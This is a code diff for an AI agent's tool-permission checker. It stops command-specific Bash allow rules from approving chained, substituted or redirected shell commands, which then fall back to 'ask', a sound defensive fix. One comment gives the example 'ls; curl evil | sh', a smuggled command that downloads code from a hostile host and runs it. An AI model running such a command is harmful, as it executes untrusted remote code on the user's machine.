@@ -6,8 +6,29 @@ import {
   PermissionCheckResult,
   PermissionPolicy,
   ToolCallRequest,
+  ToolPermissionPolicy,
   ToolPermissions,
 } from "./types.js";
+
+/**
+ * Shell syntax that chains, substitutes, or redirects commands. A Bash command
+ * pattern such as "Bash(ls*)" describes one simple command, so it must not
+ * approve a string like "ls; curl evil | sh" just because it starts with "ls".
+ */
+const SHELL_COMPOSITION = /[;&|`\n\r<>]|\$\(/;
+
+function isSimpleShellCommand(command: string): boolean {
+  return !SHELL_COMPOSITION.test(command);
+}
+
+/** Whether a policy restricts which Bash commands it applies to. */
+function constrainsBashCommand(policy: ToolPermissionPolicy): boolean {
+  const toolPatternCommand = policy.tool.match(/^Bash\((.+)\)$/)?.[1];
+  const argumentCommand = policy.argumentMatches?.command;
+  return [toolPatternCommand, argumentCommand].some(
+    (pattern) => pattern !== undefined && pattern !== "*",
+  );
+}
 
 /**
  * Checks if a tool name matches a pattern.
@@ -136,6 +157,17 @@ export function checkToolPermission(
   let matchedPolicy = undefined;
 
   for (const policy of policies) {
+    // A command-specific allow rule never approves composite shell commands;
+    // they fall through to the next policy (usually "ask").
+    if (
+      policy.permission === "allow" &&
+      toolCall.name === "Bash" &&
+      constrainsBashCommand(policy) &&
+      !isSimpleShellCommand(String(toolCall.arguments?.command ?? ""))
+    ) {
+      continue;
+    }
+
     if (
       matchesToolPattern(toolCall.name, policy.tool, toolCall.arguments) &&
       matchesArguments(toolCall.arguments, policy.argumentMatches)
